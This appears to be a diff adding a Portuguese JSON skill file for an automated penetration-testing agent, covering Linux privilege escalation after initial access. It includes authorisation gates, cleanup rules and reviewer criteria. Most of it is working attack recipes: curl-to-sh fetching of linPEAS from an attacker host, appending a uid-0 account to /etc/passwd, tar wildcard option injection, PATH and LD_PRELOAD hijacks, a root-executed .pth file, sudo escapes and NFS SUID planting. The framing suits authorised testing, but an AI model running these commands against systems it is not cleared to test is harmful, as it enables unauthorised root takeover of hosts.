@@ -1,0 +1,263 @@
+{
+  "skill": "privesc-linux",
+  "group": "operations",
+  "routed_by": "artifact",
+  "signals": [],
+  "tier": "forte",
+  "phase": "pos-acesso",
+  "gates": [
+    {
+      "contract_field": "Técnicas permitidas",
+      "applies_when": "sempre; elevação local",
+      "on_missing": "Pare e volte a `engagement-recon`"
+    },
+    {
+      "contract_field": "Persistência e modificações",
+      "applies_when": "Para enviar ferramenta ao host",
+      "on_missing": "Fique na enumeração manual"
+    },
+    {
+      "contract_field": "Tentativas de autenticação",
+      "applies_when": "Para testar senha em `su` ou `sudo`",
+      "on_missing": "Registre a senha como candidata e não teste"
+    },
+    {
+      "contract_field": "Persistência e modificações",
+      "applies_when": "Para vetor que altera o host (script de root, passwd, sudoers, unit)",
+      "on_missing": "Não altere; registre a pré-condição como \"presente, não disparada\""
+    },
+    {
+      "contract_field": "Técnicas permitidas",
+      "applies_when": "Para exploit de CVE (kernel ou userland)",
+      "on_missing": "Não execute; registre como candidato e passe a escolha a `cve-watch`"
+    }
+  ],
+  "recipes": [
+    {
+      "name": "Estabilizar o shell (PTY)",
+      "when": "Passo 1; shell sem TTY",
+      "cmd": "python3 -c 'import pty; pty.spawn(\"/bin/bash\")'     # depois: Ctrl-Z, `stty raw -echo; fg`, `export TERM=xterm`",
+      "rate_param": "",
+      "produces": "Shell interativo estável"
+    },
+    {
+      "name": "Leitura inicial barata",
+      "when": "Passo 2",
+      "cmd": "id                                    # grupos: docker, lxd, disk, shadow, adm, sudo\nsudo -n -l 2>&1                       # -n: nunca pede senha; \"a password is required\" não é tentativa\nuname -a; cat /etc/os-release\nsudo -V | head -1; pkexec --version 2>/dev/null",
+      "rate_param": "sudo -n (sem somar ao saldo)",
+      "produces": "Grupos, regras de sudo e kernel"
+    },
+    {
+      "name": "SUID/SGID",
+      "when": "Passo 3",
+      "cmd": "find / -xdev -perm -4000 -type f 2>/dev/null          # SUID\nfind / -xdev -perm -2000 -type f 2>/dev/null          # SGID\ngetcap -r / 2>/dev/null                               # capabilities\ncat /etc/crontab; ls -la /etc/cron.d /etc/cron.hourly /etc/cron.daily 2>/dev/null\ncrontab -l 2>/dev/null\nsystemctl list-timers --all 2>/dev/null\nss -tlnp 2>/dev/null                                  # serviços em escuta, inclusive loopback\nls -la /etc/passwd /etc/shadow /etc/sudoers /etc/sudoers.d 2>/dev/null\nfind /etc/systemd/system /lib/systemd/system -writable -type f 2>/dev/null\nfind / -xdev -type s -writable 2>/dev/null            # sockets Unix graváveis\ncat /etc/exports 2>/dev/null\nmount | grep -E 'nosuid|noexec' | awk '{print $3, $6}'   # onde SUID e execução não valem",
+      "rate_param": "",
+      "produces": "Binários SUID/SGID fora do padrão"
+    },
+    {
+      "name": "linPEAS: transferência",
+      "when": "Passo 4; envio permitido",
+      "cmd": "# na máquina de ataque, no diretório que contém linpeas.sh (no Kali: pacote peass, /usr/share/peass/linpeas/)\npython3 -m http.server 8000 --bind <ip_da_interface_do_alvo>",
+      "rate_param": "",
+      "produces": "linPEAS no alvo (sem brute de su)"
+    },
+    {
+      "name": "linPEAS: execução sem gravar",
+      "when": "Passo 4",
+      "cmd": "# no alvo, sem gravar o script em disco:\ncurl -s http://<atacante>:8000/linpeas.sh | sh | tee /dev/shm/pt-<id>-linpeas.out\n# depois de trazer a saída:\nrm /dev/shm/pt-<id>-linpeas.out",
+      "rate_param": "",
+      "produces": "Lista de candidatos de elevação"
+    },
+    {
+      "name": "pspy: processos de root",
+      "when": "Passo 4",
+      "cmd": "# enviado como o linPEAS; precisa ser gravado para executar\ncurl -s http://<atacante>:8000/pspy64 -o /dev/shm/pt-<id>-pspy && chmod +x /dev/shm/pt-<id>-pspy\ntimeout 15m /dev/shm/pt-<id>-pspy -pf -i 1000 | tee /dev/shm/pt-<id>-pspy.out\nrm /dev/shm/pt-<id>-pspy /dev/shm/pt-<id>-pspy.out",
+      "rate_param": "",
+      "produces": "Comandos que root executa (cron oculto)"
+    },
+    {
+      "name": "Observar processos (sem pspy)",
+      "when": "Passo 4",
+      "cmd": "while :; do ps -eo pid,user,lstart,cmd --sort=start_time | tail -5; sleep 1; done",
+      "rate_param": "",
+      "produces": "Processos novos por laço de ps"
+    },
+    {
+      "name": "Versão de kernel",
+      "when": "Passo 10",
+      "cmd": "uname -r; cat /proc/version\ncat /etc/os-release\nsudo -V | head -1\npkexec --version 2>/dev/null; dpkg -l policykit-1 polkitd 2>/dev/null; rpm -q polkit 2>/dev/null\ndpkg -l | grep -E 'linux-image|sudo ' ; rpm -q kernel sudo 2>/dev/null",
+      "rate_param": "",
+      "produces": "Kernel e build para escolha de CVE"
+    },
+    {
+      "name": "Arquivos sensíveis",
+      "when": "Passos 3 e 9",
+      "cmd": "ls -la /etc/passwd /etc/shadow /etc/sudoers /etc/sudoers.d/\nawk -F: '$2 !~ /^[x*!]/ {print $1}' /etc/passwd      # hash no próprio passwd (raro)",
+      "rate_param": "",
+      "produces": "Permissões de passwd, shadow, sudoers"
+    },
+    {
+      "name": "Cópia antes de alterar passwd",
+      "when": "Passo 6; alteração com cópia",
+      "cmd": "cp -p /etc/passwd /dev/shm/pt-<id>-passwd.orig\nopenssl passwd -6 '<senha_longa>'                                      # hash sha512crypt\necho 'pt<id>:<hash>:0:0:pt-<id>:/root:/bin/bash' >> /etc/passwd\nsu pt<id> -c id                                                        # uma autenticação: some ao saldo\n# inverso, na mesma sessão:\ncat /dev/shm/pt-<id>-passwd.orig > /etc/passwd && cmp /etc/passwd /dev/shm/pt-<id>-passwd.orig && rm /dev/shm/pt-<id>-passwd.orig",
+      "rate_param": "",
+      "produces": "Backup do original guardado"
+    },
+    {
+      "name": "Grupo docker: contêiner privilegiado",
+      "when": "Passo 9; grupo docker",
+      "cmd": "docker images                                                           # use imagem já presente\ndocker run --rm -v /:/host:ro <imagem_local> cat /host/etc/shadow      # prova por leitura, montagem somente leitura\ndocker ps -a | head                                                     # confira que nada ficou",
+      "rate_param": "",
+      "produces": "id=0 via imagem local montando a raiz"
+    },
+    {
+      "name": "NFS no_root_squash",
+      "when": "Passo 9",
+      "cmd": "cat /etc/exports                       # no alvo\nshowmount -e <alvo>                    # da máquina de ataque",
+      "rate_param": "",
+      "produces": "Exports e candidato a SUID plantado"
+    },
+    {
+      "name": "NFS: SUID pela máquina de ataque (root)",
+      "when": "Passo 9",
+      "cmd": "# na máquina de ataque, como root:\nmount -t nfs -o rw,vers=3 <alvo>:<export> /mnt/pt-<id>\ninstall -m 4755 -o root -g root <binario_estatico_de_prova> /mnt/pt-<id>/pt-<id>-prova\n# no alvo:\n<export>/pt-<id>-prova\n# inverso, na máquina de ataque:\nrm /mnt/pt-<id>/pt-<id>-prova && umount /mnt/pt-<id>",
+      "rate_param": "",
+      "produces": "Binário SUID gravado no export"
+    },
+    {
+      "name": "Prova de root (id pelo vetor)",
+      "when": "Passo 11",
+      "cmd": "id > /dev/shm/pt-<id>-prova.txt",
+      "rate_param": "",
+      "produces": "id com uid=0/euid=0 pelo vetor"
+    },
+    {
+      "name": "Conferir pré-condição de tarefa/script",
+      "when": "Passo 6; cron ou script",
+      "cmd": "ls -la <script>; namei -l <script>\ncp -p <script> /dev/shm/pt-<id>-orig && stat -c '%U:%G %a %y' <script>     # cópia e metadados\necho 'id > /dev/shm/pt-<id>-prova.txt' >> <script>\n# após a execução da tarefa:\ncat /dev/shm/pt-<id>-orig > <script>                                       # restaura conteúdo sem trocar dono nem modo\ncmp <script> /dev/shm/pt-<id>-orig && rm /dev/shm/pt-<id>-orig",
+      "rate_param": "",
+      "produces": "Dono, permissão e quem executa"
+    },
+    {
+      "name": "Wildcard em tarefa de root",
+      "when": "Passo 8",
+      "cmd": "cd <diretorio_da_tarefa>\nprintf 'id > /dev/shm/pt-<id>-prova.txt\\n' > pt-<id>.sh\ntouch -- '--checkpoint=1' '--checkpoint-action=exec=sh pt-<id>.sh'\n# após a execução:\nrm -- '--checkpoint=1' '--checkpoint-action=exec=sh pt-<id>.sh' pt-<id>.sh",
+      "rate_param": "",
+      "produces": "Opção injetada por expansão de *"
+    },
+    {
+      "name": "PATH em binário privilegiado",
+      "when": "Passo 8",
+      "cmd": "mkdir /dev/shm/pt-<id>-bin\nprintf '#!/bin/sh\\nid > /dev/shm/pt-<id>-prova.txt\\n' > /dev/shm/pt-<id>-bin/<comando_chamado>\nchmod +x /dev/shm/pt-<id>-bin/<comando_chamado>\nPATH=/dev/shm/pt-<id>-bin:$PATH <binario_vulneravel>\nrm -r /dev/shm/pt-<id>-bin",
+      "rate_param": "",
+      "produces": "Binário próprio carregado pelo PATH"
+    },
+    {
+      "name": "Carga automática de interpretador",
+      "when": "Passo 8",
+      "cmd": "python3 -c 'import site, sys; print(site.getsitepackages(), sys.path)'\nfind / -xdev -type d \\( -name site-packages -o -name dist-packages \\) -writable 2>/dev/null",
+      "rate_param": "",
+      "produces": "site-packages e sys.path graváveis"
+    },
+    {
+      "name": "Arquivo carregado por processo de root",
+      "when": "Passo 8",
+      "cmd": "echo 'import os; os.getuid()==0 and os.system(\"id > /dev/shm/pt-<id>-prova.txt\")' > <site-packages>/pt-<id>.pth\n# após o processo de root iniciar um Python:\nrm <site-packages>/pt-<id>.pth",
+      "rate_param": "",
+      "produces": "Módulo que executa id como root"
+    },
+    {
+      "name": "Sockets e serviços locais",
+      "when": "Passo 8",
+      "cmd": "ss -tlnp; ss -xlnp\nls -la /run/docker.sock /var/run/docker.sock 2>/dev/null",
+      "rate_param": "",
+      "produces": "Sockets de root acessíveis localmente"
+    },
+    {
+      "name": "sudo: escape de binário permitido",
+      "when": "Passo 7",
+      "cmd": "sudo -n find /etc/hostname -exec id \\; -quit\nsudo -n vim -c ':!id' -c ':q!'\nsudo -n env id\nsudo -n awk 'BEGIN {system(\"id\")}'",
+      "rate_param": "sudo -n (sem somar ao saldo)",
+      "produces": "id=0 por regra de sudo"
+    },
+    {
+      "name": "sudo: LD_PRELOAD (env_keep)",
+      "when": "Passo 7",
+      "cmd": "sudo -n LD_PRELOAD=/dev/shm/pt-<id>-preload.so <binario_permitido>\nrm /dev/shm/pt-<id>-preload.so pt-preload.c",
+      "rate_param": "",
+      "produces": "Biblioteca pré-carregada por sudo"
+    },
+    {
+      "name": "SUID: conferência e prova",
+      "when": "Passo 7",
+      "cmd": "ls -la <binario>; file <binario>\nstrings -n 6 <binario> | head -100                  # binário próprio: que comandos e caminhos ele chama?\nltrace <binario> 2>&1 | head; strace -f -e trace=execve <binario> 2>&1 | head",
+      "rate_param": "",
+      "produces": "Uso do binário SUID para ler, escrever ou escapar"
+    },
+    {
+      "name": "Interpretador SUID",
+      "when": "Passo 7",
+      "cmd": "# interpretador SUID\n<binario_python> -c 'import os; os.setuid(0); os.system(\"id\")'\n# leitura arbitrária: basta ler um arquivo só de root\n<binario> /etc/shadow | head -1\n# shell SUID: precisa de -p para manter o euid\n<binario_bash> -p -c id",
+      "rate_param": "",
+      "produces": "Elevação por interpretador SUID"
+    },
+    {
+      "name": "Capabilities perigosas",
+      "when": "Passo 7",
+      "cmd": "getcap -r / 2>/dev/null",
+      "rate_param": "",
+      "produces": "Binários com cap_setuid, cap_dac_*"
+    }
+  ],
+  "finding": {
+    "emits": true,
+    "reviewer_requires": "A saída de `id` com `uid=0` ou `euid=0` produzida pelo vetor nomeado, ou a leitura de um arquivo só de root, com comando, saída e horário; mais o vetor reproduzível (regra de sudo, binário e argumento, capability, arquivo gravável e quem o executa). Listagem de ferramenta mostra candidato, não elevação. Falsos positivos: SUID padrão da distribuição, regra de sudo sem escape, arquivo que root não executa, cron inativo, kernel com correção retroportada, `id` de sessão que já era root. Shell SUID, conta uid 0 ou linha em sudoers sem a remoção registrada: rejeitado. Pré-condição conferida sem disparo é `inconclusiva`; exploit de kernel sem permissão explícita invalida a prova. Reexecuta só leitura."
+  },
+  "exit": "`uid=0` provado com vetor e caminho reproduzível no `log.md`, ou cada linha da tabela de sinais com veredito e evidência; a tabela de alterações fechada (removido ou restaurado e conferido, ou pendência com caminho e motivo; túnel ou sessão usado pela skill seguinte segue aberto, nomeado) e o saldo de tentativas atualizado. Pedido parcial: o vetor pedido tem veredito; os demais ficam não avaliados. Pare antes se o host ficar instável, em condição de parada, ou quando só restar exploit sem permissão.",
+  "next": [
+    {
+      "when": "Shell que está dentro de contêiner e o limite a cruzar é o do host",
+      "skill": "container-escape"
+    },
+    {
+      "when": "Root obtido",
+      "skill": "post-exploitation"
+    },
+    {
+      "when": "Serviço interno ou sub-rede descobertos",
+      "skill": "pivoting-tunneling"
+    },
+    {
+      "when": "Versão de kernel, sudo ou polkit pede escolha de CVE",
+      "skill": "cve-watch"
+    },
+    {
+      "when": "Senha candidata que aponta para outro host ou serviço",
+      "skill": "post-exploitation"
+    },
+    {
+      "when": "Bloqueio legítimo",
+      "skill": "progression"
+    },
+    {
+      "when": "Caminho registrado e alterações fechadas",
+      "skill": "report-retest"
+    }
+  ],
+  "manual": {
+    "path": "SKILL.md",
+    "sections": [
+      "Quando usar e quando não usar",
+      "Entrada exigida",
+      "Fluxo de decisão",
+      "Regras e limites",
+      "O que o revisor exige",
+      "Sinais e vetores",
+      "Critério de saída",
+      "Próxima skill",
+      "Recursos",
+      "Referências"
+    ]
+  },
+  "sha256_skill": "feec60ecc94cd427698151aa5b5ca79b21d16897ea24d306c56e373f1a383030"
+}
